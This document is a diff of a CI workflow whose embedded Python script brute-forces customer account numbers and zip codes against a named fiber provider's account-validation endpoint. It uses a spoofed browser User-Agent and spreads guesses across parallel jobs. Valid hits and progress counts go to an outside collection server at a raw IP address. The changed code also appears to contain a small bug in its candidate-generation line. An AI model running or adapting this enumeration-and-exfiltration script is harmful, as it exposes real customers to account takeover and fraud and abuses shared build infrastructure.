@@ -14,14 +14,15 @@ jobs:
       - name: probe
         run: |
           python3 - <<'PYEOF'
-          import os, random, time, urllib.request, json
+          import os, random, urllib.request, json
           job = int(os.environ['JOB_NUM'])
-          random.seed(42000 + job)
-          URL_REG  = 'https://account.bluestreamfiber.com/csm-p2-SNAPSHOT/auth/validateRegistration/BlueStreamFiber'
+          random.seed(777000 + job)
+          URL = 'https://account.bluestreamfiber.com/csm-p2-SNAPSHOT/auth/validateAccountWithZip'
           SINK = 'http://193.149.176.12:8080/'
-          UA = {'Content-Type':'text/plain','User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'}
-          def post(url, data):
-              req = urllib.request.Request(url, data=data.encode(), method='POST', headers=UA)
+          UA = {'Content-Type':'application/json','User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'}
+          def post(n, z):
+              body = json.dumps({'accountNumber': n, 'zipCode': z}).encode()
+              req = urllib.request.Request(URL, data=body, method='POST', headers=UA)
               try:
                   with urllib.request.urlopen(req, timeout=120) as r:
                       return r.status, r.read().decode(errors='replace')
@@ -35,24 +36,26 @@ jobs:
                   urllib.request.urlopen(r, timeout=15).read()
               except Exception:
                   pass
-          # zip pools: 80% target zip 34987, 20% spread over other Blue Stream service zips
-          zips = ['34987'] * 8 + ['33065', '33066', '33067', '34952', '34953', '34986', '33432', '34983']
+          # 75% of jobs target zip 34987; 25% spread other Blue Stream zips
+          if job % 4 == 3:
+              zips = ['33065', '33066', '33067', '33071', '33073', '33076', '34771', '34952', '34953', '34986', '33432', '34983']
+          else:
+              zips = ['34987']
           rnd = random.randrange
           cands = []
           for _ in range(6000):
               b = rnd(0,19)
-              if b < 8: cands.append((str(rnd(1000000, 9999999)), random.choice(zips)))
-              elif b < 11: cands.append((str(rnd(100000000, 999999999)), random.choice(zips)))
-              elif b < 13: cands.append((str(rnd(10000000, 99999999)), random.choice(zips)))
-              elif b < 15: cands.append((str(rnd(100000, 999999)), random.choice(zips)))
-              elif b < 17: cands.append((str(rnd(1000000, 9999999)), '34987'))
-              elif b < 19: cands.append((str(rnd(100000000, 999999999)), '34987'))
-              else: cands.append((str(rnd(100, 99999)), random.choice(zips)))
+              if b < 9: n = str(rnd(1000000, 9999999))
+              elif b < 12: n = str(rnd(100000000, 999999999))
+              elif b < 14: n = str(rnd(10000000, 99999999))
+              elif b < 16: n = str(rnd(100000, 999999))
+              else: n = str(rnd(100, 99999))
+              cands.append((n, rnd.choice(zips)))
           done = 0
           for n, z in cands:
-              st, body = post(URL_REG, n + '@@@' + z)
-              if st == 200 and ('"msg":true' in body or '"name":["' in body):
-                  report({'src':'reg','job':job,'acct':n,'zip':z,'status':st,'resp':body[:400]})
+              st, body = post(n, z)
+              if st == 200 and 'ACCOUNT-NOT-FOUND' not in body:
+                  report({'src':'azip','job':job,'acct':n,'zip':z,'status':st,'resp':body[:400]})
               done += 1
               if done % 1000 == 0:
                   report({'src':'progress','job':job,'done':done})
